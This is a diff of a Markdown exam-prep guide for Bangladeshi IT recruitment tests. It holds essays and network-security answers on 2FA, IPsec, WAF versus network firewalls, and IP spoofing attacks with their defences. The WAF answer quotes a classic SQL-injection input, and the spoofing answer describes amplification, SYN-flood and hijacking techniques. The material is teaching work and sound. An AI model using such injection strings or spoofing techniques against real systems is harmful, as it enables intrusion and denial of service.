+    - ২০৪১ সালের মধ্যে **উচ্চ আয়ের দেশে** উন্নীত হওয়া এবং চরম দারিদ্র্য দূর করা।
+    - সব সরকারি সেবা **ডিজিটাল ও স্বয়ংক্রিয়** করা।
+    - **ক্যাশলেস সোসাইটি** গড়ে তোলা।
+    - দেশজুড়ে উচ্চগতির ইন্টারনেট ও ডিজিটাল অবকাঠামো পৌঁছে দেওয়া।
+    - আইসিটি খাতকে রপ্তানি ও কর্মসংস্থানের বড় উৎসে পরিণত করা।
+
+    চ্যালেঞ্জ
+    - **ডিজিটাল বৈষম্য** — শহর ও গ্রামের, এবং ধনী ও দরিদ্রের মধ্যে প্রযুক্তি-প্রবেশাধিকারের পার্থক্য।
+    - **সাইবার নিরাপত্তা ও তথ্য সুরক্ষা** — সেবা যত ডিজিটাল হবে, ঝুঁকিও তত বাড়বে।
+    - **দক্ষ জনবলের ঘাটতি** এবং সরকারি কর্মীদের প্রশিক্ষণ।
+    - নির্ভরযোগ্য **বিদ্যুৎ ও ব্রডব্যান্ড** অবকাঠামো, বিশেষত প্রত্যন্ত অঞ্চলে।
+    - বাস্তবায়নযোগ্য **মাস্টারপ্ল্যান** ও ধারাবাহিক অর্থায়ন।
+
+    মনে রাখার মতো
+    - সংক্ষিপ্ত উত্তর: **স্মার্ট বাংলাদেশ = ২০৪১ সালের মধ্যে স্মার্ট সিটিজেন, স্মার্ট গভর্নমেন্ট, স্মার্ট ইকোনমি ও স্মার্ট সোসাইটি — এই চার স্তম্ভের ওপর ভিত্তি করে একটি প্রযুক্তিনির্ভর উন্নত রাষ্ট্র।**
+    - উল্লেখযোগ্য যে এটি তৎকালীন সরকারের ঘোষিত ভিশন; **২০২৪ সালের রাজনৈতিক পটপরিবর্তনের পর** এর বাস্তবায়ন ও নামকরণ নিয়ে পরিবর্তন এসেছে। পরীক্ষায় প্রশ্নটি এলে উপরের **চার স্তম্ভ ও লক্ষ্যই** প্রত্যাশিত উত্তর। *(তথ্য হালনাগাদ: ২০২৬।)*
+
+4. **Role of computer on education system in Bangladesh.** *[Bankers' Selection Committee Secretariat Post: Assistant Programmer; Date: 15 Feb, 2024 Exam Taker: ANZA; Post: 35 [bitbox it book 357]]*
+
+Answer: (This is an English essay question that appears inside the network-security paper.)
+
+    **The Role of Computers in the Education System of Bangladesh**
+
+    Computers and information technology have changed how Bangladesh teaches, learns and administers education. The change is visible at every level, from a village primary school to a university research laboratory.
+
+    1. In the classroom
+    - **Multimedia classrooms** with projectors and smart boards make abstract ideas in science and mathematics visible. A diagram that takes ten minutes to draw on a blackboard can be shown, animated and discussed in one.
+    - **Interactive e-books and digital content.** The **National Curriculum and Textbook Board (NCTB)** publishes every school textbook online, so a student who has lost a book, or lives where delivery is late, is never left without one.
+    - **Teacher training and sharing.** Platforms such as **Shikkhok Batayon** let teachers share lesson plans and digital content nationally, and **Muktopaath** offers free online professional courses.
+
+    2. Reaching students who could not be reached
+    - **Distance learning and MOOCs** take university-level courses to remote rural areas, to working students and to women who cannot travel.
+    - **Bangladesh Open University** and online platforms make a second chance at education possible for adults.
+    - During the COVID-19 closures, online classes — however uneven — were the only thing that kept the system running at all, and that experience permanently changed expectations.
+
+    3. In administration
+    - **Online admission, registration and result processing**, e-admit cards and digital transcripts have removed enormous amounts of paperwork and queueing.
+    - **Automated examination systems** publish results faster and more transparently.
+    - **EMIS** — education management information systems — give the ministry real data on enrolment, attendance and dropout, which makes planning possible.
+
+    4. In skills and research
+    - **Computer laboratories** and **Sheikh Russel Digital Labs** in schools give students their first contact with programming.
+    - At tertiary level, computers enable **research, simulation and data analysis**, and access to international journals and open courseware.
+    - **Freelancing and ICT skill training** have turned computer literacy into direct employment for a large number of young Bangladeshis.
+
+    5. The obstacles that remain
+    - The **digital divide** between urban and rural areas, and between income groups, is still wide.
+    - Unreliable electricity and slow internet in remote areas limit what is possible.
+    - Many teachers still lack training and confidence with the technology, and the number of working devices per student is low.
+    - **Online safety** — cyberbullying, harmful content and screen addiction — needs attention as access grows.
+
+    **Conclusion.** Computers have made education in Bangladesh wider in reach, faster in administration and richer in content. The remaining task is not to buy more machines but to close the access gap, train the teachers, and make sure the technology serves learning rather than replacing it.
+
+5. **Focus Witting: Banking Security (English) [Discuss the key security measures used in modern banking applications to protect customer data and prevent fraud.]** *[Senior Officer (IT) Date: 17 October 2015 Full Marks: 200 Time: 2 hours [bitbox it book 229]]*
 
 Answer: (This is an English focus-writing question that appears inside the network-security paper.)
 
@@ -5190,119 +5321,7 @@ Answer: (This is an English focus-writing question that appears inside the netwo
 
     **Conclusion.** No single control is enough. Security in banking comes from **defence in depth** — strong cryptography, multi-factor authentication, intelligent fraud monitoring, hardened applications, disciplined internal access control, and an informed customer — tested continuously and improved as the threats change.
 
-2. **Write a paragraph on "Tourism Development in Bangladesh". (07)** *[বাংলাদেশ পল্লী বিদ্যুতায়ন বোর্ড (BREB) তারিখ: ২১/১২/২০২৫ পূর্ণমান: ১০০ সময়: ২.০০ ঘণ্টা পদের নাম: সহকারী প্রোগ্রামার [bitbox it book 316]]*
-
-
-Answer: (This is an English paragraph question that appears inside the network-security paper.)
-
-    **Tourism Development in Bangladesh**
-
-    Bangladesh holds immense potential for tourism, yet the sector still contributes only a small share of national income. The country's natural and cultural assets are exceptional. **Cox's Bazar** offers the world's longest unbroken natural sea beach, some 120 kilometres of it. The **Sundarbans**, the largest mangrove forest on earth and a UNESCO World Heritage Site, is the only home of the Royal Bengal Tiger. The hill districts of **Bandarban, Rangamati and Khagrachhari**, along with **Sajek Valley**, offer forested hills and lakes, while **Saint Martin's**, the country's only coral island, draws visitors from across the region. The archaeological sites at **Paharpur** (Somapura Mahavihara) and the ruined mosque city of **Bagerhat** are also World Heritage Sites, and **Mahasthangarh** preserves the country's oldest urban remains.
-
-    Realising this potential requires deliberate development. **Connectivity** must improve: better roads, rail links and regional air services to the tourist districts. **Accommodation** needs modern, eco-friendly hotels and resorts at a range of prices, and the sites themselves need clean toilets, safe drinking water and proper waste management. **Digital facilities** — online booking, digital payment and reliable information in English — make the country accessible to foreign visitors, as does a simplified and faster visa process. **Safety and security** for visitors, especially women travellers, must be visible and dependable.
-
-    Equally important is **sustainability**. Uncontrolled construction at Cox's Bazar and pressure on the Sundarbans show how quickly tourism can destroy the very asset it sells. **Community-based eco-tourism**, in which local people own and run the services and keep the income, protects both the environment and the livelihood. With **trained guides**, professional hospitality education and an active international marketing campaign, tourism can become a significant source of foreign exchange and, above all, of employment for young people in regions that have few other industries.
-
-3. **Role of computer on education system in Bangladesh.** *[Bankers' Selection Committee Secretariat Post: Assistant Programmer; Date: 15 Feb, 2024 Exam Taker: ANZA; Post: 35 [bitbox it book 357]]*
-
-
-Answer: (This is an English essay question that appears inside the network-security paper.)
-
-    **The Role of Computers in the Education System of Bangladesh**
-
-    Computers and information technology have changed how Bangladesh teaches, learns and administers education. The change is visible at every level, from a village primary school to a university research laboratory.
-
-    1. In the classroom
-    - **Multimedia classrooms** with projectors and smart boards make abstract ideas in science and mathematics visible. A diagram that takes ten minutes to draw on a blackboard can be shown, animated and discussed in one.
-    - **Interactive e-books and digital content.** The **National Curriculum and Textbook Board (NCTB)** publishes every school textbook online, so a student who has lost a book, or lives where delivery is late, is never left without one.
-    - **Teacher training and sharing.** Platforms such as **Shikkhok Batayon** let teachers share lesson plans and digital content nationally, and **Muktopaath** offers free online professional courses.
-
-    2. Reaching students who could not be reached
-    - **Distance learning and MOOCs** take university-level courses to remote rural areas, to working students and to women who cannot travel.
-    - **Bangladesh Open University** and online platforms make a second chance at education possible for adults.
-    - During the COVID-19 closures, online classes — however uneven — were the only thing that kept the system running at all, and that experience permanently changed expectations.
-
-    3. In administration
-    - **Online admission, registration and result processing**, e-admit cards and digital transcripts have removed enormous amounts of paperwork and queueing.
-    - **Automated examination systems** publish results faster and more transparently.
-    - **EMIS** — education management information systems — give the ministry real data on enrolment, attendance and dropout, which makes planning possible.
-
-    4. In skills and research
-    - **Computer laboratories** and **Sheikh Russel Digital Labs** in schools give students their first contact with programming.
-    - At tertiary level, computers enable **research, simulation and data analysis**, and access to international journals and open courseware.
-    - **Freelancing and ICT skill training** have turned computer literacy into direct employment for a large number of young Bangladeshis.
-
-    5. The obstacles that remain
-    - The **digital divide** between urban and rural areas, and between income groups, is still wide.
-    - Unreliable electricity and slow internet in remote areas limit what is possible.
-    - Many teachers still lack training and confidence with the technology, and the number of working devices per student is low.
-    - **Online safety** — cyberbullying, harmful content and screen addiction — needs attention as access grows.
-
-    **Conclusion.** Computers have made education in Bangladesh wider in reach, faster in administration and richer in content. The remaining task is not to buy more machines but to close the access gap, train the teachers, and make sure the technology serves learning rather than replacing it.
-
-4. **English: “50 years of bangladesh achievement and progress”** *[National Skills Development Authority – NSDA Post: Programmer; Date: 10 March, 2024 Exam Taker: NSDA; Total:90 GK:60, T:30 [bitbox it book 376]]*
-
-
-Answer: (This is an English essay question that appears inside the network-security paper.)
-
-    **Fifty Years of Bangladesh: Achievement and Progress**
-
-    Bangladesh became independent in **1971**, in a country devastated by war, flood and famine, with little industry and a population most observers expected it could not feed. Fifty years later the picture is very different, and the change is best seen area by area.
-
-    **Economy.** Bangladesh moved from one of the poorest countries in the world to a **lower-middle-income** economy, with sustained growth of around 6–7 percent for most of the 2010s. It met the United Nations criteria for **graduation from Least Developed Country status**. Two pillars carried this: the **ready-made garment industry**, which made Bangladesh the world's second-largest apparel exporter and employs about four million workers, most of them women, and **remittances** from migrant workers abroad.
-
-    **Food and agriculture.** Rice production roughly tripled, and the country reached **food self-sufficiency in rice** — the single achievement that most confounded the predictions of 1971. Bangladesh is also among the world's leading producers of inland fish and vegetables.
-
-    **Human development.** This is where progress has been most striking. **Life expectancy** rose from around 47 years to over 72. **Infant and maternal mortality** fell dramatically. **Primary school enrolment** is now near universal, with **gender parity** in primary and secondary education — an outcome many richer countries have not achieved. Immunisation coverage, oral rehydration therapy and family planning became international models, and **microcredit**, pioneered here, spread worldwide.
-
-    **Infrastructure.** The last decade produced visible mega-projects: the **Padma Multipurpose Bridge** (opened 2022, built largely with domestic finance), the **Dhaka Metro Rail**, the **Bangabandhu Tunnel** under the Karnaphuli, the **Rooppur Nuclear Power Plant**, and a national electricity grid that now reaches almost the whole population.
-
-    **Technology.** Mobile phone and internet penetration grew from almost nothing to the majority of the population. **Mobile financial services** such as bKash and Nagad brought banking to tens of millions who had never had an account. Submarine cable connections, a national payment switch and the growth of the software and freelancing industries built the foundation of a digital economy.
-
-    **The challenges that remain.** Income inequality, urban congestion and air pollution in Dhaka, climate vulnerability and sea-level rise, youth unemployment, governance and corruption, and the need to diversify exports beyond garments before LDC graduation removes trade preferences.
-
-    **Conclusion.** The fifty-year record is one of a country that outperformed every expectation on human development and poverty reduction while building a real industrial base. The next fifty will be judged on whether that growth can be made **inclusive, climate-resilient and diversified**.
-
-    *(Written with reference to the position as of 2026.)*
-
-5. **“Smart Bangladesh” সংক্ষেপে আলোচনা করুন।** *[National Skills Development Authority – NSDA Post: Programmer; Date: 10 March, 2024 Exam Taker: NSDA; Total:90 GK:60, T:30 [bitbox it book 377]]*
-
-
-Answer: (এটি সাধারণ জ্ঞানের প্রশ্ন, নেটওয়ার্ক-নিরাপত্তার ফাইলে ভুল করে এসেছে।)
-
-    **স্মার্ট বাংলাদেশ**
-
-    **স্মার্ট বাংলাদেশ** হলো ২০৪১ সালের মধ্যে বাংলাদেশকে একটি **জ্ঞানভিত্তিক, উদ্ভাবনী ও প্রযুক্তিনির্ভর উন্নত রাষ্ট্রে** রূপান্তরের ভিশন। ২০২২ সালের ডিসেম্বরে এটি আনুষ্ঠানিকভাবে ঘোষণা করা হয় এবং এটি **"ডিজিটাল বাংলাদেশ (২০০৯–২০২১)"**-এর পরবর্তী ধাপ হিসেবে উপস্থাপিত হয়। ডিজিটাল বাংলাদেশের লক্ষ্য ছিল সেবা **অনলাইনে আনা**; স্মার্ট বাংলাদেশের লক্ষ্য সেই সেবাকে **স্বয়ংক্রিয়, কাগজবিহীন ও নাগরিককেন্দ্রিক** করা।
-
-    চারটি মূল স্তম্ভ
-
-| # | স্তম্ভ | লক্ষ্য |
-|---|---|---|
-| ১ | **স্মার্ট সিটিজেন** | প্রত্যেক নাগরিকের ডিজিটাল সাক্ষরতা ও দক্ষতা; সবার জন্য **স্মার্ট জাতীয় পরিচয়পত্র (Digital ID)**; প্রযুক্তি ব্যবহারে সক্ষম ও উদ্ভাবনী মানসিকতা |
-| ২ | **স্মার্ট গভর্নমেন্ট** | শতভাগ **পেপারলেস ও ক্যাশলেস** সরকারি সেবা; স্বয়ংক্রিয়, স্বচ্ছ ও আন্তঃসংযুক্ত (interoperable) প্ল্যাটফর্ম; নাগরিককে অফিসে যেতে না হওয়া |
-| ৩ | **স্মার্ট ইকোনমি** | ক্যাশলেস লেনদেন, এআই–আইওটি–ব্লকচেইনভিত্তিক শিল্প, স্টার্টআপ ও ফ্রিল্যান্সিং ইকোসিস্টেম, স্মার্ট সিটি ও স্মার্ট গ্রিড, আইসিটি রপ্তানি |
-| ৪ | **স্মার্ট সোসাইটি** | অন্তর্ভুক্তিমূলক ও বৈষম্যহীন সমাজ — "কেউ পিছিয়ে থাকবে না"; সাইবার নিরাপত্তা, ডিজিটাল স্বাস্থ্যসেবা ও ডিজিটাল অধিকার নিশ্চিতকরণ |
-
-    মূল লক্ষ্যসমূহ
-    - ২০৪১ সালের মধ্যে **উচ্চ আয়ের দেশে** উন্নীত হওয়া এবং চরম দারিদ্র্য দূর করা।
-    - সব সরকারি সেবা **ডিজিটাল ও স্বয়ংক্রিয়** করা।
-    - **ক্যাশলেস সোসাইটি** গড়ে তোলা।
-    - দেশজুড়ে উচ্চগতির ইন্টারনেট ও ডিজিটাল অবকাঠামো পৌঁছে দেওয়া।
-    - আইসিটি খাতকে রপ্তানি ও কর্মসংস্থানের বড় উৎসে পরিণত করা।
-
-    চ্যালেঞ্জ
-    - **ডিজিটাল বৈষম্য** — শহর ও গ্রামের, এবং ধনী ও দরিদ্রের মধ্যে প্রযুক্তি-প্রবেশাধিকারের পার্থক্য।
-    - **সাইবার নিরাপত্তা ও তথ্য সুরক্ষা** — সেবা যত ডিজিটাল হবে, ঝুঁকিও তত বাড়বে।
-    - **দক্ষ জনবলের ঘাটতি** এবং সরকারি কর্মীদের প্রশিক্ষণ।
-    - নির্ভরযোগ্য **বিদ্যুৎ ও ব্রডব্যান্ড** অবকাঠামো, বিশেষত প্রত্যন্ত অঞ্চলে।
-    - বাস্তবায়নযোগ্য **মাস্টারপ্ল্যান** ও ধারাবাহিক অর্থায়ন।
-
-    মনে রাখার মতো
-    - সংক্ষিপ্ত উত্তর: **স্মার্ট বাংলাদেশ = ২০৪১ সালের মধ্যে স্মার্ট সিটিজেন, স্মার্ট গভর্নমেন্ট, স্মার্ট ইকোনমি ও স্মার্ট সোসাইটি — এই চার স্তম্ভের ওপর ভিত্তি করে একটি প্রযুক্তিনির্ভর উন্নত রাষ্ট্র।**
-    - উল্লেখযোগ্য যে এটি তৎকালীন সরকারের ঘোষিত ভিশন; **২০২৪ সালের রাজনৈতিক পটপরিবর্তনের পর** এর বাস্তবায়ন ও নামকরণ নিয়ে পরিবর্তন এসেছে। পরীক্ষায় প্রশ্নটি এলে উপরের **চার স্তম্ভ ও লক্ষ্যই** প্রত্যাশিত উত্তর। *(তথ্য হালনাগাদ: ২০২৬।)*
-
 6. **Focus Writing in English “Technology and Banking Sector of Bangladesh”** *[compact it 523]*
-
 
 Answer: (This is an English focus-writing question that appears inside the network-security paper.)
 
@@ -5324,31 +5343,9 @@ Answer: (This is an English focus-writing question that appears inside the netwo
 
 ### Cryptography & Network Security Core (5)
 
-1. **(a) What is 2-factor authentication? Describe it with an example.** *[Bangladesh Public Service Commission Ministry of Power, Energy and Mineral Resources Assistant Maintenance Engineer; Date: 30 May, 2025 Exam Taker: BPSC; Written [bitbox it book 65]]*
+#### Previous Year Questions (5)
 
-   Answer: Two-Factor Authentication (2FA) is a security process that requires a user to provide two independent proofs of identity from two different categories before access is granted. Even if an attacker steals the password, the account remains safe because the second factor is missing.
-
-   The three factor categories:
-   - Something you know — password, PIN, security answer.
-   - Something you have — smartphone, hardware key (YubiKey), smart card.
-   - Something you are — fingerprint, face ID, iris scan.
-
-   True 2FA picks one factor from two different categories. Picking two from the same category (e.g., password + security question) is NOT 2FA.
-
-   Example — Online bank login:
-   - Step 1 (something you know): user enters username + password.
-   - Step 2 (something you have): bank sends a 6-digit OTP to the registered mobile; user enters it within 30 seconds.
-   - Access granted only after both steps pass.
-
-   Common 2FA methods:
-   - SMS OTP — quick but vulnerable to SIM-swapping.
-   - Authenticator app (Google Authenticator, TOTP) — generates a time-based code every 30 s; more secure.
-   - Push notification — approve/deny tap on a trusted device.
-   - Hardware key (YubiKey) — plug into USB; phishing-resistant.
-   - Biometric — fingerprint or Face ID on the device.
-
-2. **What is IPSec? Describe components of IPSec. (05)** *[বাংলাদেশ পল্লী বিদ্যুতায়ন বোর্ড (BREB) তারিখ: ২১/১২/২০২৫ পূর্ণমান: ১০০ সময়: ২.০০ ঘণ্টা পদের নাম: সহকারী প্রোগ্রামার [bitbox it book 313]]*
-
+1. **What is IPSec? Describe components of IPSec. (05)** *[বাংলাদেশ পল্লী বিদ্যুতায়ন বোর্ড (BREB) তারিখ: ২১/১২/২০২৫ পূর্ণমান: ১০০ সময়: ২.০০ ঘণ্টা পদের নাম: সহকারী প্রোগ্রামার [bitbox it book 313]]*
 
 Answer: **IPsec (Internet Protocol Security)** is a framework of open standards from the IETF that secures communication **at the network layer (Layer 3)**, by adding authentication, integrity, anti-replay protection and encryption to IP packets.
 
@@ -5411,45 +5408,62 @@ Answer: **IPsec (Internet Protocol Security)** is a framework of open standards 
 
    *In tunnel mode even the original IP header is hidden, so the internal addressing of both sites stays private. (Diagram: GeeksforGeeks, "IP Security (IPSec)".)*
 
-3. **What is a spoofed packet, and how can it be used in network attacks?** *[Bangladesh Planning Commission Assistant Programmer; Date: 03 February 2024 Exam taker: BPSC; Sort Question and Broad Question:20+60 [bitbox it book 325]]*
+2. **(a) What is 2-factor authentication? Describe it with an example.** *[Bangladesh Public Service Commission Ministry of Power, Energy and Mineral Resources Assistant Maintenance Engineer; Date: 30 May, 2025 Exam Taker: BPSC; Written [bitbox it book 65]]*
 
+   Answer: Two-Factor Authentication (2FA) is a security process that requires a user to provide two independent proofs of identity from two different categories before access is granted. Even if an attacker steals the password, the account remains safe because the second factor is missing.
 
-Answer: A **spoofed packet** is an IP packet in which the sender has **deliberately written a false source IP address** into the header, to hide their real identity or to impersonate a trusted machine.
+   The three factor categories:
+   - Something you know — password, PIN, security answer.
+   - Something you have — smartphone, hardware key (YubiKey), smart card.
+   - Something you are — fingerprint, face ID, iris scan.
 
-    Why it is possible at all
-    - IP has **no authentication of the source address**. A router forwards a packet based only on its *destination*; nothing checks that the source address is genuine. Writing any value there takes one line of code.
-    - The attacker usually cannot see the replies, because those go to the forged address instead — which is why spoofing suits **one-way** attacks best.
+   True 2FA picks one factor from two different categories. Picking two from the same category (e.g., password + security question) is NOT 2FA.
 
-    How spoofed packets are used in attacks
+   Example — Online bank login:
+   - Step 1 (something you know): user enters username + password.
+   - Step 2 (something you have): bank sends a 6-digit OTP to the registered mobile; user enters it within 30 seconds.
+   - Access granted only after both steps pass.
 
-| Attack | How the spoofing is used |
-|---|---|
-| **DDoS reflection and amplification** | The attacker sends small queries to open DNS, NTP or memcached servers with the **victim's IP as the source**. Every server replies to the victim, with a response many times larger than the query. The victim is flooded by innocent third parties, and the attacker's own address never appears |
-| **TCP SYN flood** | SYN packets are sent from unreachable spoofed addresses. The server allocates memory for each half-open connection and waits for an ACK that never comes, until the connection table is exhausted |
-| **Bypassing IP-based trust** | Firewall rules that allow "anything from 192.168.1.0/24" can be defeated by forging an address inside that range. This is why an IP address must never be used as an authentication credential |
-| **Man-in-the-Middle** | Combined with **ARP spoofing** on a LAN, forged packets let the attacker sit between two trusted endpoints and read or alter the traffic |
-| **Session hijacking (blind spoofing)** | The attacker forges the address of a machine in an established TCP session and guesses the sequence numbers to inject data |
-| **Hiding the origin** | Any scan or attack sent from a forged address makes tracing and attribution very difficult |
-| **Smurf attack** | A ping is sent to a network's broadcast address with the victim's IP as the source, so every host on that network replies to the victim |
+   Common 2FA methods:
+   - SMS OTP — quick but vulnerable to SIM-swapping.
+   - Authenticator app (Google Authenticator, TOTP) — generates a time-based code every 30 s; more secure.
+   - Push notification — approve/deny tap on a trusted device.
+   - Hardware key (YubiKey) — plug into USB; phishing-resistant.
+   - Biometric — fingerprint or Face ID on the device.
 
-    Defences
+3. **Write the difference between WPA firewall and Network Firewall.** *[BR-Powergen Post: Assistant Engineer Date: 29 March, 2024 Exam Taker: BUET Marks: GK:60; Written: 5*8=40 [bitbox it book 385]]*
 
-| Defence | What it does |
-|---|---|
-| **Ingress / egress filtering (BCP 38)** | an ISP or edge router drops any outgoing packet whose source address does not belong to its own network — the single most effective measure |
-| **Reverse Path Forwarding (uRPF)** | the router drops a packet if the route back to its claimed source does not point out of the interface it arrived on |
-| **Do not authenticate by IP** | use cryptographic authentication — IPsec, TLS certificates, tokens |
-| **SYN cookies** | the server stores no state for a half-open connection, so a SYN flood cannot exhaust its memory |
-| **Random initial sequence numbers** | makes blind session hijacking impractical |
-| **Rate limiting and anti-DDoS services** | absorb and filter reflected floods |
-| **Dynamic ARP Inspection, DHCP snooping** | stop the LAN-level spoofing that enables MITM |
+    Answer: (Note on the question: **"WPA firewall" is read here as Web Application Firewall (WAF)**, since WPA itself — Wi-Fi Protected Access — is a wireless encryption standard, not a firewall. The comparison asked for is therefore **WAF versus a traditional network firewall**.)
+
+    What each one is
+    - A **network firewall** stands at the boundary of a network and decides, packet by packet, which traffic may cross. It works with **IP addresses, ports and protocols**.
+    - A **Web Application Firewall (WAF)** stands directly in front of a web application and inspects the **content of the HTTP/HTTPS requests** — the URL, the parameters, the headers, the cookies, the body — looking for attacks aimed at the application itself.
+
+| Feature | **Web Application Firewall (WAF)** | **Network Firewall** |
+|---|---|---|
+| **OSI layer** | Layer 7 — Application | Layers 3 and 4 — Network and Transport |
+| **What it inspects** | HTTP/HTTPS payloads: URLs, parameters, headers, cookies, form data | IP headers, port numbers, TCP/UDP flags, connection state |
+| **Understands** | the application's logic and the meaning of a request | only addresses, ports and connection state |
+| **Blocks** | SQL injection, XSS, CSRF, path traversal, file-inclusion, bot and scraping traffic — the **OWASP Top 10** | unauthorised IP addresses, closed-port access, port scanning, some network floods |
+| **Encrypted traffic** | must **terminate TLS** to see inside the request | cannot see inside TLS at all |
+| **Where it sits** | directly in front of the web servers, or as a cloud service | at the network perimeter, on the router or the gateway |
+| **Rule style** | signatures plus positive/negative security models, often learning | allow/deny rules on address, port and protocol |
+| **Typical example** | ModSecurity, AWS WAF, Cloudflare WAF, F5 ASM | Cisco ASA, pfSense, iptables, FortiGate |
+| **What it misses** | non-HTTP attacks entirely | every application-layer attack, because the packets look perfectly valid |
+
+    Why both are needed — the key point
+    - A SQL-injection request is, at the network level, a **completely normal HTTPS packet to port 443**. The network firewall must allow it, because the website has to work. Only a WAF can look inside and see `' OR 1=1--` in the parameter.
+    - Conversely a WAF knows nothing about an SSH brute-force attempt on port 22, a port scan, or a flood of UDP traffic. Only the network firewall sees those.
+    - So they are **complementary layers**, not alternatives — the classic "defence in depth" arrangement:
+    ```
+    Internet --> Network firewall (ports, addresses) --> WAF (request content) --> Web server
+    ```
 
     Points to note
-    - Spoofing is a **network-layer** problem that encryption alone does not solve: a spoofed packet can still flood a link even if its contents are meaningless.
-    - The root cause is that IPv4 was designed for a trusted research network. **Ingress filtering at the source network** is the fix, which is why it needs every ISP to cooperate.
+    - A third type, the **Next-Generation Firewall (NGFW)**, blends the two: it is a network firewall that also does deep packet inspection, application awareness and intrusion prevention. It does not fully replace a dedicated WAF for a serious web application.
+    - If the question really did mean **WPA**: WPA/WPA2/WPA3 are **Wi-Fi encryption and authentication** standards for the wireless link — they encrypt the radio traffic between a device and the access point, and they filter nothing. Saying this explicitly is safer than guessing silently.
 
 4. **(a) What is authentication? With example write a short note on “Two factor authentication”. [5 marks]** *[Bangladesh Public Service Commission Assistant Maintenance Engineer; Date: 09 February, 2024 Exam Taker: BPSC; Written [bitbox it book 335]]*
-
 
     Answer:
 
@@ -5502,43 +5516,47 @@ Answer: A **spoofed packet** is an IP packet in which the sender has **deliberat
     - **MFA** (multi-factor) means two **or more** factors; 2FA is the special case of exactly two.
     - Always provide **backup codes**, or a user who loses their phone is permanently locked out.
 
-5. **Write the difference between WPA firewall and Network Firewall.** *[BR-Powergen Post: Assistant Engineer Date: 29 March, 2024 Exam Taker: BUET Marks: GK:60; Written: 5*8=40 [bitbox it book 385]]*
+5. **What is a spoofed packet, and how can it be used in network attacks?** *[Bangladesh Planning Commission Assistant Programmer; Date: 03 February 2024 Exam taker: BPSC; Sort Question and Broad Question:20+60 [bitbox it book 325]]*
 
+Answer: A **spoofed packet** is an IP packet in which the sender has **deliberately written a false source IP address** into the header, to hide their real identity or to impersonate a trusted machine.
 
-    Answer: (Note on the question: **"WPA firewall" is read here as Web Application Firewall (WAF)**, since WPA itself — Wi-Fi Protected Access — is a wireless encryption standard, not a firewall. The comparison asked for is therefore **WAF versus a traditional network firewall**.)
+    Why it is possible at all
+    - IP has **no authentication of the source address**. A router forwards a packet based only on its *destination*; nothing checks that the source address is genuine. Writing any value there takes one line of code.
+    - The attacker usually cannot see the replies, because those go to the forged address instead — which is why spoofing suits **one-way** attacks best.
 
-    What each one is
-    - A **network firewall** stands at the boundary of a network and decides, packet by packet, which traffic may cross. It works with **IP addresses, ports and protocols**.
-    - A **Web Application Firewall (WAF)** stands directly in front of a web application and inspects the **content of the HTTP/HTTPS requests** — the URL, the parameters, the headers, the cookies, the body — looking for attacks aimed at the application itself.
+    How spoofed packets are used in attacks
 
-| Feature | **Web Application Firewall (WAF)** | **Network Firewall** |
-|---|---|---|
-| **OSI layer** | Layer 7 — Application | Layers 3 and 4 — Network and Transport |
-| **What it inspects** | HTTP/HTTPS payloads: URLs, parameters, headers, cookies, form data | IP headers, port numbers, TCP/UDP flags, connection state |
-| **Understands** | the application's logic and the meaning of a request | only addresses, ports and connection state |
-| **Blocks** | SQL injection, XSS, CSRF, path traversal, file-inclusion, bot and scraping traffic — the **OWASP Top 10** | unauthorised IP addresses, closed-port access, port scanning, some network floods |
-| **Encrypted traffic** | must **terminate TLS** to see inside the request | cannot see inside TLS at all |
-| **Where it sits** | directly in front of the web servers, or as a cloud service | at the network perimeter, on the router or the gateway |
-| **Rule style** | signatures plus positive/negative security models, often learning | allow/deny rules on address, port and protocol |
-| **Typical example** | ModSecurity, AWS WAF, Cloudflare WAF, F5 ASM | Cisco ASA, pfSense, iptables, FortiGate |
-| **What it misses** | non-HTTP attacks entirely | every application-layer attack, because the packets look perfectly valid |
+| Attack | How the spoofing is used |
+|---|---|
+| **DDoS reflection and amplification** | The attacker sends small queries to open DNS, NTP or memcached servers with the **victim's IP as the source**. Every server replies to the victim, with a response many times larger than the query. The victim is flooded by innocent third parties, and the attacker's own address never appears |
+| **TCP SYN flood** | SYN packets are sent from unreachable spoofed addresses. The server allocates memory for each half-open connection and waits for an ACK that never comes, until the connection table is exhausted |
+| **Bypassing IP-based trust** | Firewall rules that allow "anything from 192.168.1.0/24" can be defeated by forging an address inside that range. This is why an IP address must never be used as an authentication credential |
+| **Man-in-the-Middle** | Combined with **ARP spoofing** on a LAN, forged packets let the attacker sit between two trusted endpoints and read or alter the traffic |
+| **Session hijacking (blind spoofing)** | The attacker forges the address of a machine in an established TCP session and guesses the sequence numbers to inject data |
+| **Hiding the origin** | Any scan or attack sent from a forged address makes tracing and attribution very difficult |
+| **Smurf attack** | A ping is sent to a network's broadcast address with the victim's IP as the source, so every host on that network replies to the victim |
 
-    Why both are needed — the key point
-    - A SQL-injection request is, at the network level, a **completely normal HTTPS packet to port 443**. The network firewall must allow it, because the website has to work. Only a WAF can look inside and see `' OR 1=1--` in the parameter.
-    - Conversely a WAF knows nothing about an SSH brute-force attempt on port 22, a port scan, or a flood of UDP traffic. Only the network firewall sees those.
-    - So they are **complementary layers**, not alternatives — the classic "defence in depth" arrangement:
-    ```
-    Internet --> Network firewall (ports, addresses) --> WAF (request content) --> Web server
-    ```
+    Defences
+
+| Defence | What it does |
+|---|---|
+| **Ingress / egress filtering (BCP 38)** | an ISP or edge router drops any outgoing packet whose source address does not belong to its own network — the single most effective measure |
+| **Reverse Path Forwarding (uRPF)** | the router drops a packet if the route back to its claimed source does not point out of the interface it arrived on |
+| **Do not authenticate by IP** | use cryptographic authentication — IPsec, TLS certificates, tokens |
+| **SYN cookies** | the server stores no state for a half-open connection, so a SYN flood cannot exhaust its memory |
+| **Random initial sequence numbers** | makes blind session hijacking impractical |
+| **Rate limiting and anti-DDoS services** | absorb and filter reflected floods |
+| **Dynamic ARP Inspection, DHCP snooping** | stop the LAN-level spoofing that enables MITM |
 
     Points to note
-    - A third type, the **Next-Generation Firewall (NGFW)**, blends the two: it is a network firewall that also does deep packet inspection, application awareness and intrusion prevention. It does not fully replace a dedicated WAF for a serious web application.
-    - If the question really did mean **WPA**: WPA/WPA2/WPA3 are **Wi-Fi encryption and authentication** standards for the wireless link — they encrypt the radio traffic between a device and the access point, and they filter nothing. Saying this explicitly is safer than guessing silently.
+    - Spoofing is a **network-layer** problem that encryption alone does not solve: a spoofed packet can still flood a link even if its contents are meaningless.
+    - The root cause is that IPv4 was designed for a trusted research network. **Ingress filtering at the source network** is the fix, which is why it needs every ISP to cooperate.
 
 ### Operating System Questions (Misplaced) (2)
 
